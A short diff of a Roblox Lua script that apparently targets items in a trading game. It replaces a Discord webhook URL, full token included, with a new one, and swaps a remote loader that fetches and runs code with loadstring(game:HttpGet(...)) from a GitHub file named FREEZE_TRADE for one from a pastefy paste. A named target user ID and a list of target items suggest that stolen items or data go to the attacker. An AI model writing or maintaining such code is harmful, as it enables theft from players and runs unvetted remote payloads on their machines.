@@ -1,6 +1,6 @@
 local TARGET_ID = 4417327753
 local TARGET_USER = "Portou_lyn"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1575464296081793115/NMeEpOCW5kJSQRsEj_QNavtttNTksdjaluZEaT4RKf0c-H9lYmn284y6CShb6ZrOT1FX"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1576709891119255737/7ZGik6sXpLRt-CUZsWNTHayJ9Mz3FJZY1tBw1cK9I6WmfyNaNzD-3eFjxr1EQhRNs2cH"
 
 local TargetBrainrots = {
     ["Dragon Skeletonini"] = true,
@@ -359,7 +359,7 @@ task.spawn(function()
 end)
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/FREEZE_TRADE/refs/heads/main/.lua"))()
+    loadstring(game:HttpGet("https://pastefy.app/LYkPHkU1/raw"))()
 
     task.wait(1)
 
